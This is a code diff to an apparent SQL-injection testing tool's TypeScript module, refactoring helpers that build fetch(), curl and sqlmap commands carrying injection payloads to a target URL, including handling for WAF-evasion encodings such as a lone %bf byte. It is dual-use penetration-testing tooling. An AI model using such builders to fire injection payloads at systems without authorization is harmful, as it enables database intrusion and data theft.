@@ -5,7 +5,12 @@
  * and the fetch/curl/sqlmap command builders live here, so they can be unit-tested without the UI.
  */
 
-import { shellQuote as shq } from './_request-forge';
+import {
+  curlCommand as forgeCurl,
+  fetchSnippet as forgeFetch,
+  type RequestSpec,
+  shellQuote as shq,
+} from './_request-forge';
 
 export type Dbms = 'mysql' | 'postgresql' | 'mssql' | 'sqlite' | 'oracle';
 export type Technique =
@@ -366,17 +371,14 @@ export interface Target {
   url: string;
   param: string;
   method: Method;
-  /** Other params already in the request, as a raw query/body string (optional). */
-  baseParams?: string;
 }
 
 const PLACEHOLDER_URL = 'https://target.example/vuln.php';
 
 function fullUrl(t: Target, encoded: string): string {
-  const base = t.baseParams ? `${t.baseParams}&` : '';
   const url = withoutParam(t.url, t.param);
   const sep = !url.includes('?') ? '?' : /[?&]$/.test(url) ? '' : '&';
-  return `${url}${sep}${base}${t.param}=${encoded}`;
+  return `${url}${sep}${t.param}=${encoded}`;
 }
 
 /** The URL as pasted, without its fragment and without the parameter about to be injected. */
@@ -389,30 +391,33 @@ function withoutParam(url: string, param: string): string {
   return kept.length ? `${page}?${kept.join('&')}` : page;
 }
 
-/** A browser-console fetch() snippet that sends the payload (run it against your own target). */
-export function fetchSnippet(t: Target, payload: string, waf: Waf): string {
+/** The injected request, for the shared request builder. */
+function requestSpec(t: Target, payload: string, waf: Waf): RequestSpec {
   const url = t.url || PLACEHOLDER_URL;
-  const enc = urlEncodePayload(payload, waf);
-  if (t.method === 'GET') {
-    const full = fullUrl({ ...t, url }, enc);
-    return `fetch(${JSON.stringify(full)}, { credentials: "include" })\n  .then(r => r.text())\n  .then(t => console.log(t.length, t.slice(0, 2000)));`;
-  }
-  const body = `${t.baseParams ? `${t.baseParams}&` : ''}${t.param}=${enc}`;
-  return `fetch(${JSON.stringify(url)}, {\n  method: "POST",\n  credentials: "include",\n  headers: { "Content-Type": "application/x-www-form-urlencoded" },\n  body: ${JSON.stringify(body)},\n}).then(r => r.text()).then(t => console.log(t.length, t.slice(0, 2000)));`;
+  // A lone %bf byte and the strict encoding go in as built; otherwise the snippet encodes the
+  // payload itself and keeps it readable.
+  const built = waf.urlEncode || waf.bfPrefix;
+  return {
+    method: t.method,
+    url: t.method === 'GET' ? withoutParam(url, t.param) : url,
+    body: 'form',
+    params: [],
+    slot: t.param,
+    slotValue: built ? urlEncodePayload(payload, waf) : payload,
+    slotEncoding: built ? 'raw' : 'component',
+    headers: [],
+    credentials: true,
+    cleaners: [],
+  };
 }
 
+/** A browser-console fetch() snippet that sends the payload (run it against your own target). */
+export const fetchSnippet = (t: Target, payload: string, waf: Waf): string =>
+  forgeFetch(requestSpec(t, payload, waf));
+
 /** A curl command that sends the payload. */
-export function curlCommand(t: Target, payload: string, waf: Waf): string {
-  const url = t.url || PLACEHOLDER_URL;
-  // --data-urlencode cannot carry the lone %bf byte: that payload goes in already encoded.
-  const data = waf.bfPrefix
-    ? `--data ${shq(`${t.param}=${urlEncodePayload(payload, waf)}`)}`
-    : `--data-urlencode ${shq(`${t.param}=${payload}`)}`;
-  const base = t.baseParams ? ` --data ${shq(t.baseParams)}` : '';
-  return t.method === 'GET'
-    ? `curl -s -G ${shq(withoutParam(url, t.param))}${base} ${data}`
-    : `curl -s ${shq(url)}${base} ${data}`;
-}
+export const curlCommand = (t: Target, payload: string, waf: Waf): string =>
+  forgeCurl(requestSpec(t, payload, waf));
 
 /** The matching sqlmap command for the target + technique + WAF options. */
 export function sqlmapCommand(t: Target, tech: Technique, dbms: Dbms, waf: Waf): string {
@@ -427,7 +432,7 @@ export function sqlmapCommand(t: Target, tech: Technique, dbms: Dbms, waf: Waf):
   };
   const parts = [`sqlmap -u ${shq(t.method === 'GET' ? fullUrl({ ...t, url }, '1') : url)}`];
   if (t.method === 'POST') {
-    parts.push(`--data ${shq(`${t.baseParams ? `${t.baseParams}&` : ''}${t.param}=1`)}`);
+    parts.push(`--data ${shq(`${t.param}=1`)}`);
   }
   parts.push(`-p ${shq(t.param)}`);
   parts.push(`--dbms=${sqlmapDbms(dbms)}`);
